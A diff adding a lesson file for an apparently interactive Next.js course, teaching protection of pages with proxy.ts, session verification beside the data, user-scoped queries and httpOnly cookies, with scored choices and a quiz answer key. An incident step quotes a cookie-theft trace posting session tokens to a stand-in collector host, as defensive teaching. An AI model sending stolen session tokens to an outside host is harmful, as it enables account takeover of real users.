@@ -1,0 +1,279 @@
+id: auth-proxy
+track: next
+kind: render
+title: Auth and proxy.ts
+summary: Protect pages (formerly middleware).
+minutes: 8
+xp: 150
+notebook: "proxy.ts runs before a route: a fast redirect for signed-out users. The real check lives next to the data: verify the session in the page, Server Action or route handler, and filter queries by the user’s id."
+explain:
+  question: Why isn’t a check in proxy.ts enough to protect a user’s data?
+  ideas:
+    - proxy.ts only decides whether a request reaches a route; it’s an optimistic first check
+    - Server Actions, route handlers and pages can be reached in other ways, so each must verify the session itself
+    - Queries must also be filtered by the signed-in user’s id so nobody can read someone else’s data
+skills:
+  - Redirect signed-out users with proxy.ts
+  - Verify the session next to the data it protects
+  - Scope database queries to the signed-in user
+  - Store sessions in secure, httpOnly cookies
+links:
+  - title: "Next.js docs: Authentication"
+    url: https://nextjs.org/docs/app/guides/authentication
+steps:
+  - type: concept
+    title: Two checks, two jobs
+    body: "proxy.ts (called middleware before Next.js 16) runs before a request reaches a route. It’s good for a fast redirect: no session cookie, go to /login. But it’s only a first filter. The check that really protects data sits next to the data: the page, Server Action or route handler verifies the session and only queries rows that belong to that user."
+    code: |-
+      // proxy.ts
+      export function proxy(req: NextRequest) {
+        if (!req.cookies.get("session")) return NextResponse.redirect(new URL("/login", req.url))
+      }
+      export const config = { matcher: ["/account/:path*"] }
+    terms:
+      - term: proxy.ts
+        meaning: Runs before matching routes; good for redirects and rewrites.
+      - term: Session
+        meaning: Proof of who is signed in, usually a signed cookie.
+      - term: httpOnly cookie
+        meaning: A cookie JavaScript in the page can’t read, so scripts can’t steal it.
+      - term: Authorization
+        meaning: Checking what a signed-in user is allowed to see or do.
+  - type: build
+    title: Protect the account page
+    body: /account shows a customer’s order history. Order the checks so signed-out users are redirected and nobody can see another customer’s orders.
+    start:
+      - query
+      - render
+    goal: Signed-out users are redirected, the session is verified on the server, and the query only returns this user’s orders.
+    setup: &a1
+      components:
+        - id: AccountPage
+          side: s
+          kb: 6
+        - id: OrderHistory
+          side: s
+          kb: 14
+    predict: "Before you run it: could someone see another customer’s orders?"
+    intro:
+      - node: browser
+        title: Open /account
+        ok: 1
+        t: 0/0
+        log: "GET /account · cookie: session=eyJ…"
+        why: A customer opens their account.
+    done:
+      node: browser
+      title: Protected
+      log: ✓ 12 orders, all belonging to user 88
+      why: A fast redirect in front, a real check next to the data.
+    blocks:
+      - id: proxy
+        name: Redirect signed-out users in proxy.ts
+        node: server
+        code: if (!req.cookies.get("session")) return NextResponse.redirect(new URL("/login", req.url))
+        log: ✓ session cookie present · continue
+        why: Signed-out visitors go to /login before any rendering.
+        missing: Signed-out visitors see an error page instead of being sent to sign in.
+      - id: verify
+        name: Verify the session in the page
+        node: server
+        code: const user = await verifySession()  // checks signature and expiry
+        log: ✓ user 88 (session valid until 18:00)
+        why: A cookie existing isn’t proof. Verify it where the data is read.
+      - id: query
+        name: Query only this user’s orders
+        node: db
+        code: "const orders = await db.order.findMany({ where: { userId: user.id } })"
+        log: ✓ 12 orders for user 88
+        why: The filter is what actually keeps other customers’ data out.
+        needs:
+          - id: verify
+            log: |-
+              ⚠ no session check: used ?user= from the URL
+              Error: /account?user=41 shows user 41’s orders
+            why: Take the user id from the verified session, never from the request.
+      - id: render
+        name: Render the order history
+        node: browser
+        code: return <OrderHistory orders={orders} />
+        log: ✓ page rendered
+        why: Only this user’s data reaches the HTML.
+        needs:
+          - id: query
+            log: "Error: orders is not defined"
+            why: Load the data first.
+  - type: choice
+    label: Ticket
+    title: Admin pages
+    body: "Sam: “We’re adding /admin for staff. Customers must never get in.” Where do you check?"
+    setup:
+      components:
+        - id: AdminPage
+          side: s
+          kb: 6
+        - id: RefundButton
+          side: c
+          kb: 3
+    choices:
+      - text: "Only in proxy.ts: redirect anyone without an admin role"
+        stars: 2
+        feedback: A good first filter, but the admin Server Actions can still be called directly. They need their own check.
+        say: Page blocked, actions still open.
+        stats:
+          - label: Admin pages
+            value: blocked
+            score: 85
+          - label: Admin actions
+            value: open
+            score: 15
+        run:
+          setup: {}
+          events:
+            - node: server
+              title: Proxy
+              ok: 1
+              t: 0:00
+              log: ✓ /admin redirects customers
+              why: Pages are protected.
+            - node: browser
+              title: Direct action call
+              ok: 0
+              t: 0:05
+              log: "Error: refundOrder() ran for a customer"
+              why: Actions don’t go through the page.
+      - text: Redirect in proxy.ts, and check the admin role again in every admin page, action and route handler
+        stars: 3
+        feedback: The proxy gives a quick redirect; the checks next to the data are what really protect it.
+        say: Customers can’t see or call anything.
+        code: |-
+          async function refundOrder(id: string) {
+            "use server"
+            const user = await verifySession()
+            if (user.role !== "admin") throw new Error("Forbidden")
+            …
+          }
+        stats:
+          - label: Admin pages
+            value: blocked
+            score: 90
+          - label: Admin actions
+            value: checked
+            score: 95
+        run:
+          setup: {}
+          events:
+            - node: server
+              title: Proxy
+              ok: 1
+              t: 0:00
+              log: ✓ /admin redirects customers
+              why: Fast first filter.
+            - node: server
+              title: Action check
+              ok: 1
+              t: 0:05
+              log: ✓ 403 Forbidden for a customer
+              why: The real protection.
+      - text: Hide the Admin link for customers
+        stars: 1
+        feedback: Anyone who types /admin still gets in.
+        say: Customer opened /admin.
+        stats:
+          - label: Admin pages
+            value: open
+            score: 5
+          - label: Admin actions
+            value: open
+            score: 5
+        run:
+          setup: {}
+          events:
+            - node: browser
+              title: Typed URL
+              ok: 0
+              t: 0:00
+              log: "Error: customer 302 opened /admin"
+              why: Hidden isn’t protected.
+  - type: choice
+    label: Incident
+    title: Sessions stolen from the browser
+    body: "Security report: a script injected through a product review read customers’ session tokens with document.cookie and sent them to another site."
+    error: |-
+      document.cookie → "session=eyJhbGciOi…"
+      POST https://collector.example/steal
+    setup: *a1
+    choices:
+      - text: Store the session in an httpOnly, Secure, SameSite cookie, and escape review text so scripts can’t run
+        stars: 3
+        feedback: httpOnly cookies can’t be read by page scripts at all, and escaping user content stops the injected script in the first place.
+        say: Session no longer readable by scripts.
+        code: |-
+          cookies().set("session", token, {
+            httpOnly: true, secure: true, sameSite: "lax", maxAge: 60 * 60 * 8,
+          })
+        run:
+          setup: {}
+          events:
+            - node: browser
+              title: Injected script
+              ok: 1
+              t: 0:00
+              log: ✓ document.cookie → "" (session not visible)
+              why: Nothing to steal.
+            - node: server
+              title: Review text
+              ok: 1
+              t: 0:00
+              log: ✓ rendered as text, not HTML
+              why: The script never runs.
+      - text: Move the token to localStorage
+        stars: 1
+        feedback: localStorage is just as readable by an injected script.
+        say: Token still stolen.
+        run:
+          setup: {}
+          events:
+            - node: browser
+              title: Injected script
+              ok: 0
+              t: 0:00
+              log: 'Error: localStorage.getItem("session") → sent to collector'
+              why: Same leak, different place.
+      - text: Make sessions expire after 15 minutes
+        stars: 2
+        feedback: Stolen sessions are useful for less time, but they’re still stolen, and users have to sign in constantly.
+        say: Shorter theft window, annoyed users.
+        run:
+          setup: {}
+          events:
+            - node: browser
+              title: Injected script
+              ok: 2
+              t: 0:00
+              log: ⚠ token stolen · valid for 15 more minutes
+              why: Limits damage, doesn’t prevent it.
+  - type: quiz
+    title: Recap
+    questions:
+      - q: What is proxy.ts best used for?
+        answers:
+          - The only security check
+          - A fast redirect or rewrite before a route runs
+          - Querying the database
+        correct: 1
+        why: It’s a first filter; real checks sit next to the data.
+      - q: Where should a page get the user id for its queries?
+        answers:
+          - From a ?user= query parameter
+          - From the verified session
+          - From localStorage
+        correct: 1
+        why: Anything in the request can be changed by the user.
+      - q: Why use an httpOnly cookie for the session?
+        answers:
+          - It’s faster
+          - Scripts in the page can’t read it
+          - It never expires
+        correct: 1
+        why: Injected scripts can’t steal what they can’t read.
